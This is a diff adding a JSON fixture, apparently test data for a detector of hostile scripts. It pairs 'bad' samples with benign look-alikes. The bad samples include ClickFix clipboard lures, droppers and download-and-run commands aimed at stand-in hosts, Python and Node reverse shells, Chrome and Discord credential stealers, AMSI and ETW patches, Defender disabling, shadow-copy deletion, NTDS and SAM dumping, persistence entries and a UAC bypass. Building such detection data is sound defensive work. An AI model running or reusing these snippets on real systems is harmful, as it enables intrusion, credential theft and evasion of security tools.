@@ -1,0 +1,256 @@
+{
+ "bad": [
+  {
+   "name": "clickfix-ps",
+   "ext": "html",
+   "text": "<h1>Verify you are human</h1><p>Press Windows + R, then Ctrl + V and press Enter</p><button onclick=\"navigator.clipboard.writeText('powershell -w hidden -nop -c iwr http://files.example.invalid/a.ps1 | iex')\">I am not a robot</button>"
+  },
+  {
+   "name": "clickfix-mshta",
+   "ext": "html",
+   "text": "<div>To fix the error press Win+R, press CTRL+V and hit Enter.</div><script>function fix(){navigator.clipboard.writeText(\"mshta https://files.example.invalid/v.hta\")}</script>"
+  },
+  {
+   "name": "clickfix-exec",
+   "ext": "html",
+   "text": "<p>Robot check: hold the Windows key and press R. Paste with Ctrl+V, then press Enter.</p><script>const t=document.createElement('textarea');t.value=atob('cG93ZXJzaGVsbCAtZW5j');document.body.appendChild(t);t.select();document.execCommand('copy');</script>"
+  },
+  {
+   "name": "smuggle",
+   "ext": "html",
+   "text": "<script>var d=atob(payload);var b=new Blob([bytes],{type:'application/octet-stream'});var a=document.createElement('a');a.href=URL.createObjectURL(b);a.download='invoice.iso';a.click();</script>"
+  },
+  {
+   "name": "dropper",
+   "ext": "js",
+   "text": "var x=new ActiveXObject('MSXML2.XMLHTTP');x.open('GET','http://files.example.invalid/p.bin',false);x.send();var s=new ActiveXObject('ADODB.Stream');s.Open();s.Type=1;s.Write(x.responseBody);s.SaveToFile(p+'\\\\u.exe',2);new ActiveXObject('WScript.Shell').Run(p+'\\\\u.exe',0);"
+  },
+  {
+   "name": "dropper",
+   "ext": "vbs",
+   "text": "Set x = CreateObject(\"MSXML2.XMLHTTP\")\r\nx.Open \"GET\", \"http://files.example.invalid/p.bin\", False\r\nx.Send\r\nSet s = CreateObject(\"ADODB.Stream\")\r\ns.Type = 1\r\ns.Open\r\ns.Write x.responseBody\r\ns.SaveToFile \"u.exe\", 2\r\nCreateObject(\"WScript.Shell\").Run \"u.exe\", 0\r\n"
+  },
+  {
+   "name": "wmi",
+   "ext": "vbs",
+   "text": "Set w = GetObject(\"winmgmts:\\\\.\\root\\cimv2:Win32_Process\")\r\nw.Create \"powershell -w hidden -c iex(irm http://files.example.invalid/x)\", null, null, pid\r\n"
+  },
+  {
+   "name": "revshell",
+   "ext": "py",
+   "text": "import socket,subprocess,os\ns=socket.socket()\ns.connect(('c2.example.invalid',4444))\nos.dup2(s.fileno(),0)\nos.dup2(s.fileno(),1)\nsubprocess.call(['cmd.exe','-i'])\n"
+  },
+  {
+   "name": "revshell",
+   "ext": "js",
+   "text": "const net=require('net'),cp=require('child_process');const sh=cp.spawn('cmd.exe',[]);const c=new net.Socket();c.connect(4444,'c2.example.invalid',()=>{c.pipe(sh.stdin);sh.stdout.pipe(c);sh.stderr.pipe(c);});"
+  },
+  {
+   "name": "excl-ext",
+   "ext": "ps1",
+   "text": "Add-MpPreference -ExclusionExtension '.exe','.dll'\r\n"
+  },
+  {
+   "name": "excl-proc",
+   "ext": "ps1",
+   "text": "Add-MpPreference -ExclusionProcess 'powershell.exe'\r\n"
+  },
+  {
+   "name": "defender-off",
+   "ext": "ps1",
+   "text": "Set-MpPreference -DisableScriptScanning $true -MAPSReporting Disabled -SubmitSamplesConsent NeverSend\r\n"
+  },
+  {
+   "name": "defender-defs",
+   "ext": "bat",
+   "text": "\"%ProgramFiles%\\Windows Defender\\MpCmdRun.exe\" -RemoveDefinitions -All\r\n"
+  },
+  {
+   "name": "shadow-resize",
+   "ext": "bat",
+   "text": "vssadmin resize shadowstorage /for=c: /on=c: /maxsize=401MB\r\n"
+  },
+  {
+   "name": "safeboot",
+   "ext": "bat",
+   "text": "bcdedit /set {default} safeboot minimal\r\nshutdown /r /f /t 0\r\n"
+  },
+  {
+   "name": "antiforensic",
+   "ext": "bat",
+   "text": "fsutil usn deletejournal /D C:\r\ncipher /w:C:\\\r\n"
+  },
+  {
+   "name": "ntds",
+   "ext": "bat",
+   "text": "ntdsutil \"ac i ntds\" \"ifm\" \"create full c:\\temp\\x\" q q\r\n"
+  },
+  {
+   "name": "recon",
+   "ext": "bat",
+   "text": "whoami /all > %temp%\\r.txt\r\nnet group \"domain admins\" /domain >> %temp%\\r.txt\r\nnltest /domain_trusts >> %temp%\\r.txt\r\ncurl -F f=@%temp%\\r.txt http://files.example.invalid/u\r\n"
+  },
+  {
+   "name": "msiexec",
+   "ext": "bat",
+   "text": "msiexec /q /i http://files.example.invalid/a.msi\r\n"
+  },
+  {
+   "name": "curl-pipe",
+   "ext": "bat",
+   "text": "curl -s http://files.example.invalid/a.bat | cmd\r\n"
+  },
+  {
+   "name": "forfiles",
+   "ext": "bat",
+   "text": "forfiles /p c:\\windows\\system32 /m notepad.exe /c \"powershell -w hidden -c iex(irm http://files.example.invalid/x)\"\r\n"
+  },
+  {
+   "name": "conhost",
+   "ext": "bat",
+   "text": "conhost.exe --headless powershell -nop -c \"irm http://files.example.invalid/x | iex\"\r\n"
+  },
+  {
+   "name": "portproxy",
+   "ext": "bat",
+   "text": "netsh interface portproxy add v4tov4 listenport=3389 connectaddress=10.0.0.9 connectport=3389\r\nnetsh advfirewall set allprofiles state off\r\n"
+  },
+  {
+   "name": "telegram",
+   "ext": "py",
+   "text": "import os,shutil,requests\nshutil.copy(os.environ['LOCALAPPDATA']+r'\\Google\\Chrome\\User Data\\Default\\Login Data','l.db')\nrequests.post('https://api.telegram.org/bot0:x/sendDocument',files={'document':open('l.db','rb')})\n"
+  },
+  {
+   "name": "stealer",
+   "ext": "py",
+   "text": "import os,sqlite3,win32crypt,requests\np=os.environ['LOCALAPPDATA']+r'\\Google\\Chrome\\User Data\\Default\\Login Data'\nfor u,n,e in sqlite3.connect(p).execute('select origin_url,username_value,password_value from logins'):\n    pw=win32crypt.CryptUnprotectData(e)\nrequests.post('http://files.example.invalid/u',json=out)\n"
+  },
+  {
+   "name": "service",
+   "ext": "bat",
+   "text": "sc create upd binPath= \"cmd /c powershell -w hidden -c iex(irm http://files.example.invalid/x)\" start= auto\r\nsc start upd\r\n"
+  },
+  {
+   "name": "amsi-patch",
+   "ext": "ps1",
+   "text": "$a=[Win32]::GetProcAddress($lib,'Amsi'+'ScanBuffer');[Win32]::VirtualProtect($a,5,0x40,[ref]$o);[Runtime.InteropServices.Marshal]::Copy($patch,0,$a,6)\r\n"
+  },
+  {
+   "name": "etw-patch",
+   "ext": "ps1",
+   "text": "$a=[Win32]::GetProcAddress($ntdll,'EtwEventWrite');[Win32]::VirtualProtect($a,1,0x40,[ref]$o);[Runtime.InteropServices.Marshal]::WriteByte($a,0xC3)\r\n"
+  },
+  {
+   "name": "comspec",
+   "ext": "ps1",
+   "text": "& ($env:ComSpec[4,24,25] -join '') ((New-Object Net.WebClient).DownloadString('http://files.example.invalid/x'))\r\n"
+  },
+  {
+   "name": "run-key",
+   "ext": "reg",
+   "text": "Windows Registry Editor Version 5.00\r\n\r\n[HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run]\r\n\"upd\"=\"powershell -w hidden -c iex(irm http://files.example.invalid/x)\"\r\n"
+  },
+  {
+   "name": "uac",
+   "ext": "bat",
+   "text": "reg add HKCU\\Software\\Classes\\ms-settings\\shell\\open\\command /ve /d \"%~f0\" /f\r\nreg add HKCU\\Software\\Classes\\ms-settings\\shell\\open\\command /v DelegateExecute /f\r\nstart fodhelper.exe\r\n"
+  },
+  {
+   "name": "webhook",
+   "ext": "js",
+   "text": "const fs=require('fs');const p=process.env.APPDATA+'/discord/Local Storage/leveldb';const t=fs.readdirSync(p).map(f=>fs.readFileSync(p+'/'+f).toString().match(/[\\w-]{24}\\.[\\w-]{6}\\.[\\w-]{27}/g));fetch('https://discord.com/api/webhooks/0/x',{method:'POST',body:JSON.stringify(t)});"
+  },
+  {
+   "name": "taskkill-av",
+   "ext": "bat",
+   "text": "net stop WinDefend\r\ntaskkill /f /im MsMpEng.exe\r\ntaskkill /f /im MBAMService.exe\r\n"
+  },
+  {
+   "name": "diskshadow",
+   "ext": "bat",
+   "text": "echo delete shadows all > %temp%\\d.txt\r\ndiskshadow /s %temp%\\d.txt\r\n"
+  },
+  {
+   "name": "esentutl",
+   "ext": "bat",
+   "text": "esentutl /y /vss C:\\Windows\\System32\\config\\SAM /d %temp%\\s\r\n"
+  }
+ ],
+ "good": [
+  {
+   "name": "copy-install",
+   "ext": "html",
+   "text": "<pre id=c>npm install left-pad</pre><button onclick=\"navigator.clipboard.writeText(document.getElementById('c').innerText)\">Copy</button>"
+  },
+  {
+   "name": "winver-help",
+   "ext": "html",
+   "text": "<p>To see your Windows version, press Windows + R, type winver and press Enter.</p>"
+  },
+  {
+   "name": "copy-winget",
+   "ext": "html",
+   "text": "<p>Open PowerShell and paste this to install:</p><button onclick=\"navigator.clipboard.writeText('winget install Microsoft.PowerToys')\">Copy</button>"
+  },
+  {
+   "name": "paste-help",
+   "ext": "html",
+   "text": "<p>Select your text, press Ctrl+C, then click here and press Ctrl+V to paste it. Press Enter to send.</p>"
+  },
+  {
+   "name": "export-csv",
+   "ext": "html",
+   "text": "<script>const b=new Blob([rows.join('\\n')],{type:'text/csv'});const a=document.createElement('a');a.href=URL.createObjectURL(b);a.download='report.csv';a.click();</script>"
+  },
+  {
+   "name": "list-shadows",
+   "ext": "bat",
+   "text": "vssadmin list shadows\r\nvssadmin list shadowstorage\r\n"
+  },
+  {
+   "name": "api-client",
+   "ext": "py",
+   "text": "import os,requests\nr=requests.post('https://api.example.invalid/v1/items',json={'name':'x'},headers={'Authorization':os.environ['TOKEN']})\nprint(r.json())\n"
+  },
+  {
+   "name": "dev-server",
+   "ext": "js",
+   "text": "const net=require('net');const {exec}=require('child_process');const s=net.createServer();s.listen(3000,()=>exec('npm run build'));"
+  },
+  {
+   "name": "msi-local",
+   "ext": "bat",
+   "text": "msiexec /i \"C:\\installers\\app.msi\" /qn /norestart\r\n"
+  },
+  {
+   "name": "fetch-release",
+   "ext": "bat",
+   "text": "curl -L -o tool.zip https://github.com/example/tool/releases/download/v1/tool.zip\r\ntar -xf tool.zip\r\n"
+  },
+  {
+   "name": "inspect-boot",
+   "ext": "bat",
+   "text": "bcdedit /enum\r\nfsutil usn queryjournal C:\r\nnetsh interface portproxy show all\r\n"
+  },
+  {
+   "name": "service-install",
+   "ext": "bat",
+   "text": "sc create MyApp binPath= \"C:\\Program Files\\MyApp\\svc.exe\" start= auto\r\nsc start MyApp\r\n"
+  },
+  {
+   "name": "defender-scan",
+   "ext": "ps1",
+   "text": "Update-MpSignature\r\nStart-MpScan -ScanType QuickScan\r\nGet-MpPreference | Select-Object ExclusionPath\r\n"
+  },
+  {
+   "name": "domain-info",
+   "ext": "bat",
+   "text": "whoami\r\nipconfig /all\r\nnet user %username% /domain\r\n"
+  },
+  {
+   "name": "safeboot-off",
+   "ext": "bat",
+   "text": "bcdedit /deletevalue {current} safeboot\r\nshutdown /r /t 30\r\n"
+  }
+ ]
+}
